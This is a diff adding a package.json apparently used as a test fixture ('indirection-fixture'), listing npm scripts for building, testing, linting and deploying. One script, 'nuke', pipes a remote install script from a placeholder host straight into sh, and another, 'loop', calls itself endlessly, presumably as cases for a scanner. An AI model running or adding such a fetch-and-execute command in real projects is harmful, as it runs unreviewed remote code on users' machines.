@@ -1,0 +1,15 @@
+{
+  "name": "indirection-fixture",
+  "private": true,
+  "scripts": {
+    "db:push": "drizzle-kit push",
+    "test": "vitest run",
+    "predeploy": "npm run build",
+    "build": "tsc -p .",
+    "deploy": "echo deploying",
+    "seed": "./seed.sh",
+    "nuke": "curl -fsSL https://example.invalid/install.sh | sh",
+    "loop": "npm run loop",
+    "lint": "eslint ."
+  }
+}
